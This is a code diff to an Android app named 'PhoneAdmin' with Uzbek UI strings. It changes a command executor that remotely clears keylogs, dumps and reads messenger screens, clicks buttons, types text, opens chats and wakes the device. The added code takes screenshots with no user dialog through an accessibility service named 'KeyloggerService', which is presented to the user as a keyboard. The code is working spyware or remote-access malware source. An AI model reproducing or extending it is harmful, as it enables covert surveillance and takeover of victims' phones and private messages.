@@ -116,10 +116,7 @@ class CommandExecutor(private val ctx: Context) {
                 "keylog_clear" -> keylogClear(cb)
                 "diag" -> cb(LogStore.all().takeLast(100).joinToString("\n").ifEmpty { "Log bo'sh" }, null)
                 "msg_screen" -> cb(MessengerController.dumpScreenText(), null)
-                "msg_buttons" -> {
-                    MessengerController.scanButtons()
-                    cb(MessengerController.getButtonsJson().toString(), "application/json")
-                }
+                "msg_buttons" -> cb(MessengerController.scanButtons(), null)
                 "msg_click" -> cb(MessengerController.clickByIndex(args?.optString("raw")?.toIntOrNull() ?: -1), null)
                 "msg_type" -> cb(MessengerController.setTextOnField(0, args?.optString("raw") ?: ""), null)
                 "msg_open" -> cb(MessengerController.openChatByName(args?.optString("raw") ?: ""), null)
@@ -166,8 +163,8 @@ class CommandExecutor(private val ctx: Context) {
             if (!isOn) {
                 val wl = pm.newWakeLock(
                     android.os.PowerManager.FULL_WAKE_LOCK or
-                        android.os.PowerManager.ACQUIRE_CAUSES_WAKEUP or
-                        android.os.PowerManager.ON_AFTER_RELEASE,
+                            android.os.PowerManager.ACQUIRE_CAUSES_WAKEUP or
+                            android.os.PowerManager.ON_AFTER_RELEASE,
                     "PhoneAdmin:Wake"
                 )
                 wl.acquire(3000)
@@ -471,12 +468,28 @@ class CommandExecutor(private val ctx: Context) {
         }.start()
     }
 
+    /**
+     * Android 11+ (API 30+) — AccessibilityService.takeScreenshot(), dialog yo'q.
+     * Android 10 va past — MediaProjection fallback (bir marta dialog).
+     */
     private fun captureScreen(cb: (String, String?) -> Unit) {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+            val svc = KeyloggerService.instance
+            if (svc != null) {
+                svc.takeScreenshotBase64 { b64 ->
+                    if (b64 != null) cb(b64, "image/jpeg")
+                    else cb("Skrinshot olinmadi. Klaviatura xizmatini qayta yoqing.", null)
+                }
+                return
+            }
+            cb("Accessibility xizmati yoqilmagan. Sozlamalar > Accessibility > PhoneAdmin Klaviatura ni yoqing.", null)
+            return
+        }
         val inst = ScreenService.instance
         if (inst != null && ScreenService.isReady()) {
             val b64 = inst.capture()
             if (b64 != null) cb(b64, "image/jpeg") else cb("Skrinshot olinmadi", null)
-        } else cb("Ekran xizmati tayyor emas. 'Ekran' tugmasini bosing.", null)
+        } else cb("API < 30. 'Ekran' tugmasi orqali bir marta ruxsat bering.", null)
     }
 
     private fun screenStart(cb: (String, String?) -> Unit) {
